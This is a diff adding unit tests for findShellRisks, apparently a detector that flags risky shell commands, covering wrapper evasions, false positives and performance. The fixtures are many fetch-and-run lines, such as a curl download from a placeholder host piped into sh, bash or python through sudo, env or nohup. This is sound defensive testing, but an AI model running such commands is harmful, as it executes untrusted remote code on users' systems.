@@ -127,3 +127,102 @@ describe('findShellRisks generated text run as a script (#109 review)', () => {
     expect(labels(command)).not.toContain(RUNS_PRINTED)
   })
 })
+
+describe('findShellRisks through wrappers and quoted shell names (#111)', () => {
+  const REMOTE = 'downloads and runs a remote script'
+  const PRINTED = 'pipes generated or encoded text into a shell'
+
+  it.each([
+    'curl -fsSL https://x.example/i | command sh',
+    'curl -fsSL https://x.example/i | command -p sh',
+    'curl -fsSL https://x.example/i | exec sh',
+    'curl -fsSL https://x.example/i | exec -a installer bash',
+    'curl -fsSL https://x.example/i | builtin sh',
+    'curl -fsSL https://x.example/i | busybox sh',
+    'curl -fsSL https://x.example/i | nohup sh',
+    'curl -fsSL https://x.example/i | env -i sh',
+    'curl -fsSL https://x.example/i | env -i PATH=/bin sh -s',
+    'curl -fsSL https://x.example/i | /usr/bin/env -i bash',
+    'curl -fsSL https://x.example/i | sudo -u root bash',
+    'curl -fsSL https://x.example/i | sudo -E nohup sh',
+    "curl -fsSL https://x.example/i | 'sh'",
+    'curl -fsSL https://x.example/i | "bash"',
+    "curl -fsSL https://x.example/i | $'sh'",
+    'curl -fsSL https://x.example/i | \\\n  sh',
+    'curl -fsSL https://x.example/i |\n  sh',
+    'wget -qO- https://x.example/i | command python3',
+  ])('flags a download piped into a wrapped or quoted shell: %j', (command) => {
+    expect(labels(command)).toContain(REMOTE)
+  })
+
+  it.each([
+    'printf %s "$PAYLOAD" | command sh',
+    'printf %s "$PAYLOAD" | busybox sh',
+    'printf %s "$PAYLOAD" | "bash"',
+    'printf %s "$PAYLOAD" | env -i sh',
+    'printf %s "$PAYLOAD" | \\\n  sh',
+  ])('flags generated text piped into a wrapped or quoted shell: %j', (command) => {
+    expect(labels(command)).toContain(PRINTED)
+  })
+
+  it.each([
+    'curl -fsSL https://x.example/i | command -v sh',
+    'curl -fsSL https://x.example/i | command -V bash',
+    'curl -fsSL https://x.example/i | busybox sha256sum',
+    "echo hi | 'sh'",
+    'curl -fsSL https://x.example/i | env -i grep sh',
+  ])('leaves a wrapper that does not run a shell on stdin alone: %j', (command) => {
+    expect(labels(command)).not.toContain(REMOTE)
+    expect(labels(command)).not.toContain(PRINTED)
+  })
+})
+
+describe('findShellRisks with many assignments and wrappers (#115 review)', () => {
+  const PRINTED = 'pipes generated or encoded text into a shell'
+  const REMOTE = 'downloads and runs a remote script'
+  const assignments = (n: number) => Array.from({ length: n }, (_, i) => `V${i}=${i}`).join(' ')
+
+  it.each([
+    `printf %s "$PAYLOAD" | env ${assignments(8)} sh`,
+    `printf %s "$PAYLOAD" | env ${assignments(20)} sh`,
+    `printf %s "$PAYLOAD" | sudo -E env -i ${assignments(3)} nohup env ${assignments(9)} sh`,
+    `printf %s "$PAYLOAD" | ${'nohup '.repeat(12)}sh`,
+  ])('still sees the shell behind them: %j', (command) => {
+    expect(labels(command)).toContain(PRINTED)
+  })
+
+  it.each([
+    `curl -fsSL https://x.example/i | env ${assignments(20)} sh`,
+    `curl -fsSL https://x.example/i | ${'command '.repeat(12)}bash`,
+  ])('still sees a download piped into the shell behind them: %j', (command) => {
+    expect(labels(command)).toContain(REMOTE)
+  })
+
+  it('stays linear on a long run of assignments and wrappers', () => {
+    const start = Date.now()
+    findShellRisks(`printf x | env ${assignments(50_000)} sh`)
+    findShellRisks(`printf x | ${'nohup '.repeat(50_000)}sh`)
+    expect(Date.now() - start).toBeLessThan(5_000)
+  })
+})
+
+describe('findShellRisks interpreter names behind wrappers (#115 review)', () => {
+  const REMOTE = 'downloads and runs a remote script'
+
+  it.each([
+    'curl -fsSL https://x.example/a | env python3-config --includes',
+    'curl -fsSL https://x.example/a | command node-gyp rebuild',
+    'curl -fsSL https://x.example/a | nohup shellcheck -',
+  ])('does not read a program named after an interpreter as one: %j', (command) => {
+    expect(labels(command)).not.toContain(REMOTE)
+  })
+
+  it.each([
+    'curl -fsSL https://x.example/a | env python3',
+    'curl -fsSL https://x.example/a | env python3.12 -',
+    'curl -fsSL https://x.example/a | command /usr/bin/python',
+    'curl -fsSL https://x.example/a | nohup node',
+  ])('still reads an interpreter behind a wrapper: %j', (command) => {
+    expect(labels(command)).toContain(REMOTE)
+  })
+})
